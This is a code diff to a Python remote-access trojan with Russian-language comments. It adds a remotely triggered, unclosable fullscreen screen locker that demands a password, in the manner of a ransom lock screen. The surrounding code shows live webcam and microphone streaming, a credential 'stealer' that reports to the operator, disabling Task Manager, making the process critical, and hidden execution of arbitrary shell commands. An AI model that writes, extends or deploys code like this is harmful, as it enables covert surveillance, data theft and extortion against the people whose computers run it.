@@ -43,6 +43,7 @@ loop = None
 _stream_state = {"running": False, "fps": 15, "quality": 50, "maxw": 800}
 _mic_running = False
 _cam_running = False
+_locker_window = None
 
 def send_ws_json(payload):
     if ws_conn and loop and loop.is_running():
@@ -54,7 +55,7 @@ def send_ws_bin(payload):
         try: asyncio.run_coroutine_threadsafe(ws_conn.send(payload), loop)
         except: pass
 
-# ---- ЭФФЕКТЫ (Рабочие) ----
+# ---- ЭФФЕКТЫ ----
 
 def run_bsod(duration=5):
     if not HAVE_TK: return
@@ -70,7 +71,6 @@ def run_bsod(duration=5):
 
 def run_flip():
     try:
-        # Переворот экрана через WinAPI
         ctypes.windll.user32.keybd_event(0x12, 0, 0, 0) # Alt
         ctypes.windll.user32.keybd_event(0x28, 0, 0, 0) # Down
         ctypes.windll.user32.keybd_event(0x28, 0, 2, 0)
@@ -99,6 +99,29 @@ def run_shake(duration=5):
         threading.Thread(target=shake, daemon=True).start()
         root.mainloop()
     threading.Thread(target=_show, daemon=True).start()
+
+def run_locker(password, text):
+    global _locker_window
+    if not HAVE_TK: return
+    if _locker_window and _locker_window.winfo_exists(): _locker_window.deiconify(); return
+    _locker_window = tk.Tk()
+    _locker_window.attributes("-fullscreen", True)
+    _locker_window.attributes("-topmost", True)
+    _locker_window.configure(bg="black")
+    _locker_window.protocol("WM_DELETE_WINDOW", lambda: None)
+    tk.Label(_locker_window, text="⚠ ВНИМАНИЕ", fg="red", bg="black", font=("Consolas", 30, "bold")).pack(pady=50)
+    tk.Label(_locker_window, text=text, fg="white", bg="black", font=("Consolas", 20), wraplength=1000).pack(pady=20)
+    if password:
+        tk.Label(_locker_window, text="Введите пароль для разблокировки:", fg="gray", bg="black", font=("Consolas", 14)).pack(pady=(30,5))
+        pwd_entry = tk.Entry(_locker_window, show="*", font=("Consolas", 16), bg="#222", fg="white", insertbackground="white")
+        pwd_entry.pack(pady=10)
+        def check_pwd(event=None):
+            if pwd_entry.get() == password:
+                _locker_window.destroy()
+                globals()['_locker_window'] = None
+        pwd_entry.bind("<Return>", check_pwd)
+        tk.Button(_locker_window, text="Разблокировать", command=check_pwd, bg="#333", fg="white").pack(pady=10)
+    _locker_window.mainloop()
 
 # ---- ЗАЩИТА ----
 
@@ -169,7 +192,6 @@ def stream_mic():
     _mic_running = True
     def callback(indata, frames, time, status):
         if _mic_running:
-            # Конвертируем Float32 (-1.0 до 1.0) в Int16 для браузера
             try:
                 audio_int16 = (indata * 32767).astype(np.int16).tobytes()
                 send_ws_bin(b"MIC:" + audio_int16)
@@ -203,6 +225,11 @@ def handle_command(cmd):
         url = args
         if not url.startswith(("http://", "https://")): url = "https://" + url
         webbrowser.open(url)
+    elif name == "lock_pc":
+        p = args.split("|||", 1)
+        pwd = p[0].replace("lock_pc ", "").strip()
+        txt = p[1] if len(p) > 1 else "Заблокировано"
+        threading.Thread(target=run_locker, args=(pwd, txt), daemon=True).start()
 
     elif name == "make_critical": make_critical()
     elif name == "disable_taskmgr": disable_taskmgr()
@@ -214,7 +241,6 @@ def handle_command(cmd):
         send_ws_json({"type": "log", "text": f"[STEALER]\n{info}"})
 
     else:
-        # Shell команды
         try:
             flags = getattr(subprocess, "CREATE_NO_WINDOW", 0)
             r = subprocess.check_output(cmd, shell=True, stderr=subprocess.STDOUT, timeout=10, creationflags=flags).decode("cp866", errors="ignore")
